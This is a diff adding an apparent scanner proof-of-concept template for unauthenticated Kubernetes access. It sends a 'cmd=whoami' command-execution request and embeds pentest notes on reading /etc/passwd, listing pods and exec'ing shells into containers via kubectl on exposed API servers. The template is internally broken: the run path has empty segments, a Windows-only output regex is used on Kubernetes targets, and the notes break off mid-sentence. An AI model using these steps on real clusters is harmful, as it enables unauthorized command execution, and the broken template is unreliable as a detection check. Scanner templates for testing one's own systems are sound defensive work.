@@ -1,0 +1,119 @@
+Id:
+VulnIde: 'vuln-Tss-0072-2'
+Name: 'kubernetes（k8s未授权）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/run///'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      cmd=whoami
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)(^|[^a-z0-9_:\\])(nt authority\\(?:system|local service|network service)|[a-z][a-z0-9_.-]{1,31}\\(?:administrator|admin|system|user|root|guest|www-data|nobody))( |$|[^a-z0-9_.\\-])'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】杂七杂八的笔记
+
+  https://github.com/neargle/my-re0-k8s-security
+
+  好文章
+
+  https://www.jianshu.com/p/e443b3171253
+
+  k8s未授权
+
+  https://www.freebuf.com/news/196993.html
+
+  k8s的理解(master、node、pod)、认证机制等等
+
+  https://security.tencent.com/index.php/blog/msg/183
+
+  腾讯蓝军总结的k8s攻击手法
+
+  https://jimmysong.io/kubernetes-handbook/guide/auth-with-kubeconfig-or-token.html
+
+  k8s的一些操作
+
+  https://ruyueattention.github.io/2022/03/03/kunbernetes配置不当漏洞利用/
+
+  如月博客
+
+  https://github.com/Metarget/metarget
+
+  k8s漏洞环境搭建
+
+  cat /proc/1/cgroup 查看是不是k8s
+
+
+
+
+
+  cat /etc/passwd 和which kubectl 以及一些kubectl的命令查看判断
+
+
+
+
+
+  kubtctl.exe -s ip:port get pods 获取所有节点
+
+  # kubectl get pods --all-namespaces
+
+  
+
+  .\kubectl.exe -s 192.168.64.134:8080 --namespace=ability exec -it abilitygateway-54d9f4754d-p2m9s bash 进入对应节点的容器环境
+
+  有时候会报错可以尝试用/bin/sh /bin/bash之类
+
+  kubectl --insecure-skip-tls-verify -s 
+
+  https://192.168.5.174:6443/
+
+  --token="" -n kube-system get pods 带token访问api-server
+
+  
+
+  k8s的运维控制台 (需要全端口扫出来，有时候点击跳过--可能是控制面板未授权漏洞能看到pods、nodes
+
+
+
+
+
+  https://security.tencent.com/index.php/blog/msg/174
+
+  文章中的攻击k8s payload
+
+  
+
+  https://ruyueattention.github.io/2022/03/03/kunbernetes配置不当漏洞利用/
+
+  Api Server 未授权(6443、8080、80端口
+
+  1、pod相当于容器 node是宿主机 
+
+  2、容器的ip一般为172.16 宿主机
+  【判定依据】响应体出现 Windows `whoami` 的输出结构（`域\用户名`，如 `nt authority\system`、`xx\administrator`）——命令执行结果回显，是硬证据。
+  【已知边界】已用正则限定到真实账户名格式；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-1891）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://192.168.5.174:6443'
+PocType: yaml
+PocNum: 1
+Hash: ""
